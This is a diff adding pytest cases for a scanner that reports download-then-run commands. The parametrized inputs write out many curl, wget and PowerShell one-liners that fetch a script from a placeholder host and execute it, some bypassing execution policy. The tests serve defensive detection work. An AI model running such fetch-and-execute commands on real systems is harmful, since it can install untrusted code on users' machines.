@@ -554,3 +554,67 @@ def test_adversarial_input_scans_in_bounded_time(tool, tmp_path, capsys, build):
     started = time.perf_counter()
     scan_text(tool, capsys, tmp_path, text)
     assert time.perf_counter() - started < 5, "scan time grew faster than the input"
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "Invoke-WebRequest https://example.test/a.ps1 -OutFile 'a.ps1'; powershell -ExecutionPolicy Bypass -File a.ps1",
+        "iwr https://example.test/a.ps1 -OutFile a.ps1; powershell -NoProfile -ExecutionPolicy Bypass -File a.ps1",
+        "iwr https://example.test/a.ps1 -OutFile a.ps1; powershell -ep bypass -f a.ps1",
+        "iwr https://example.test/a.ps1 -OutFile a.ps1; pwsh -ExecutionPolicy Bypass -File a.ps1",
+        "curl -fsSLo x.sh https://example.test/i && sh x.sh",
+        "curl -Lo x.sh https://example.test/i && sh x.sh",
+        "wget -qO x.sh https://example.test/i && sh x.sh",
+        "wget -Ox.sh https://example.test/i && sh x.sh",
+        "curl -o/tmp/x.sh https://example.test/i && sh /tmp/x.sh",
+        "curl --output=x.sh https://example.test/i && sh x.sh",
+        "wget --output-document=x.sh https://example.test/i && sh x.sh",
+        'wget "https://example.test/install.sh" && sh install.sh',
+        "wget 'https://example.test/install.sh' && sh install.sh",
+        "wget -q https://example.test/install.sh -P /tmp && sh /tmp/install.sh",
+        "wget --directory-prefix=/opt/x https://example.test/install.sh && sh /opt/x/install.sh",
+        "curl -o a.sh https://example.test/i && (sh a.sh)",
+        "curl -o a.sh https://example.test/i && sh $PWD/a.sh",
+    ],
+)
+def test_more_spellings_of_download_then_run_are_reported(tool, tmp_path, capsys, text):
+    code, report, _ = scan_text(tool, capsys, tmp_path, f"Run this:\n{text}\n")
+    assert code == 1, text
+    assert "download_execute" in rules(report), text
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "curl -O https://example.test/install.sh && echo done",
+        "wget https://example.test/notes.txt -O notes.txt && cat notes.txt",
+        "curl -o x.sh https://example.test/i && sh y.sh",
+        "wget -q https://example.test/install.sh -P /tmp && sh /tmp/other.sh",
+        "iwr https://example.test/a.ps1 -OutFile a.ps1; powershell -ExecutionPolicy Bypass -File b.ps1",
+    ],
+)
+def test_running_something_else_stays_clean_with_the_new_spellings(
+    tool, tmp_path, capsys, text
+):
+    code, report, _ = scan_text(tool, capsys, tmp_path, f"Run this:\n{text}\n")
+    assert code == 0, (text, report)
+
+
+@pytest.mark.parametrize(
+    "build",
+    [
+        lambda: "curl " * 80000 + "\n",
+        lambda: "iex " * 80000 + "\n",
+        lambda: "powershell " * 40000 + "\n",
+        lambda: "base64 " * 50000 + "\n",
+        lambda: "a \\\n" * 100000,
+    ],
+)
+def test_more_adversarial_shapes_scan_in_bounded_time(tool, tmp_path, capsys, build):
+    import time
+
+    text = build()
+    started = time.perf_counter()
+    scan_text(tool, capsys, tmp_path, text)
+    assert time.perf_counter() - started < 5, "scan time grew faster than the input"
